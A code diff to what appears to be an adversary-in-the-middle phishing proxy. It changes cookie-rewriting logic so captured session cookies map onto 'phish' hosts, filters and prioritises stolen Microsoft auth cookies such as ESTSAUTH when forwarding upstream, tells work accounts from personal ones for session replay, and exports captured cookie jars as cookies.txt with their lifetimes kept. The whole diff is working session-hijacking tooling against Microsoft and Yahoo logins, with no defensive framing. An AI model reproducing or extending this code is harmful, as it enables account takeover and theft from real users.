@@ -138,7 +138,15 @@ function rewriteSetCookie(value, options) {
     if (!domainValue || domainIsOurs) setAttr(cookie, 'domain', baseDomain);
     setAttr(cookie, 'secure', null);
   } else if (domainAttr && domainIsOurs) {
-    setAttr(cookie, 'domain', baseDomain);
+    // Opt-in (`host_cookie_scope: true`): a Domain that names the origin host is
+    // a deliberately NARROW cookie and stays on the matching phish host; only
+    // broad/parent domains re-point at the apex. Needed where the origin uses a
+    // narrow cookie and a broad "cleaner" of the same name (Yahoo AS vs
+    // AS=COOKIECLEANER) - collapsing both onto the apex lets the cleaner delete
+    // the live cookie. Default off, so Microsoft is unchanged.
+    const dv = domainValue ? String(domainValue).toLowerCase().replace(/^\./, '') : '';
+    const narrow = options.hostCookieScope && dv && dv === origHost && phishHost;
+    setAttr(cookie, 'domain', narrow ? phishHost : baseDomain);
   }
 
   // SameSite=None is invalid without Secure, and Chromium drops it silently.
@@ -163,6 +171,72 @@ function rewriteSetCookieList(values, options) {
 function rewriteHeaderUrl(value, rewriteUrl) {
   if (typeof value !== 'string' || !value) return value;
   return rewriteUrl(value);
+}
+
+// Last two labels. Microsoft's fleet stays inside .com/.net two-label parents
+// (microsoft.com, live.com, office.com, msauth.net); this is enough to reproduce
+// the browser's own cookie scoping without a public-suffix dependency.
+function registrableDomain(host) {
+  const parts = String(host || '').toLowerCase().replace(/^\./, '').split('.').filter(Boolean);
+  return parts.length <= 2 ? parts.join('.') : parts.slice(-2).join('.');
+}
+
+// The rewrite collapses every captured cookie onto the phish apex, so without
+// this the browser sends the *whole merged jar* to every phish host. A real
+// browser scopes by domain: an `.live.com` cookie never goes to
+// `account.microsoft.com`, and an `accounts.google.com` one never goes to
+// `mail.google.com`. Rebuild the outbound header from the current request but
+// drop cookies the jar knows came from another registrable domain, then cap the
+// size (IIS answers "Request Too Long" past ~16 KB).
+function filterCookieHeaderForUpstream(header, jar, origHost, maxBytes = 15000, extraDomains = []) {
+  if (!header || !jar || !jar.cookies) return header;
+  const base = registrableDomain(origHost);
+  const extra = new Set((extraDomains || []).map(registrableDomain));
+  const byName = new Map();
+  for (const c of jar.cookies.values()) {
+    if (!byName.has(c.name)) byName.set(c.name, []);
+    byName.get(c.name).push(c);
+  }
+  const keep = [];
+  for (const raw of String(header).split(';')) {
+    const t = raw.trim();
+    if (!t) continue;
+    const eq = t.indexOf('=');
+    const name = eq > 0 ? t.slice(0, eq) : t;
+    const recs = byName.get(name);
+    // Not in the jar => set by page JS; keep it.
+    if (!recs) { keep.push({ t, auth: 1 }); continue; }
+    const inScope = recs.some((c) => !c.origHost || c.origHost === origHost
+      || registrableDomain(c.origHost) === base || extra.has(registrableDomain(c.origHost)));
+    if (!inScope) continue;
+    const auth = /^(__Host-|__Secure-|ESTSAUTH|ESTSAUTHPERSISTENT|x-ms-|MSP|AAD|SID|SSO|UAID)/i.test(name) ? 0 : 1;
+    keep.push({ t, auth });
+  }
+  keep.sort((a, b) => a.auth - b.auth);
+  let size = 0;
+  const out = [];
+  for (const c of keep) {
+    if (size + c.t.length + 2 > maxBytes) break;
+    out.push(c.t);
+    size += c.t.length + 2;
+  }
+  return out.join('; ');
+}
+
+// A captured AAD `ESTSAUTH` is the one cookie that tells a work/school session
+// from a personal MSA one. Consumer jars never carry it (their SSO lives in
+// `__Host-MSAAUTHP` / `MSPAuth` on live.com), so the two replays can stay on
+// their native authority: work folds `consumers` -> `common` so the captured
+// ESTSAUTH silent-auths, consumer stays on `consumers` and hands off to
+// login.live.com. Without this split a consumer replay is folded into
+// `common`, AAD bounces it back to live.com, and the app never settles.
+function isWorkJar(jar) {
+  try {
+    return !!(jar && typeof jar.snapshot === 'function'
+      && jar.snapshot().some((c) => c && /^ESTSAUTH/i.test(c.name)));
+  } catch (err) {
+    return false;
+  }
 }
 
 // ---------------------------------------------------------------------------
@@ -203,7 +277,8 @@ class CookieJar {
       baseDomain: meta.baseDomain,
       phishHost: meta.phishHost,
       origHost: meta.origHost,
-      origDomains: meta.origDomains || []
+      origDomains: meta.origDomains || [],
+      hostCookieScope: meta.hostCookieScope
     });
     if (!rewritten) return null;
     const parsed = parseSetCookie(rewritten);
@@ -306,7 +381,9 @@ class CookieJar {
     return jar;
   }
 
-  // Netscape cookies.txt. A leading dot marks a domain-wide cookie.
+  // Netscape cookies.txt. A leading dot marks a domain-wide cookie. Expiry is
+  // seconds since epoch (0 = session cookie); a captured Max-Age is converted to
+  // an absolute time so a replayed jar keeps its fixed lifetime.
   toNetscape() {
     const lines = [
       '# Netscape HTTP Cookie File',
@@ -317,7 +394,7 @@ class CookieJar {
       const domain = c.domain ? `.${c.domain}` : (c.phishHost || '');
       const includeSub = c.domain ? 'TRUE' : 'FALSE';
       const secure = c.secure ? 'TRUE' : 'FALSE';
-      const expiry = c.expires ? Math.floor(c.expires / 1000) : 0;
+      const expiry = c.expires ? Math.floor(c.expires / 1000) : (c.maxAge ? Math.floor((this.clock() + c.maxAge * 1000) / 1000) : 0);
       lines.push([domain, includeSub, c.path || '/', secure, expiry, c.name, c.value].join('\t'));
     }
     return `${lines.join('\n')}\n`;
@@ -384,6 +461,9 @@ module.exports = {
   rewriteSetCookie,
   rewriteSetCookieList,
   rewriteHeaderUrl,
+  filterCookieHeaderForUpstream,
+  isWorkJar,
+  registrableDomain,
   parseCookieHeader,
   serialiseCookieHeader,
   isDomainOf,
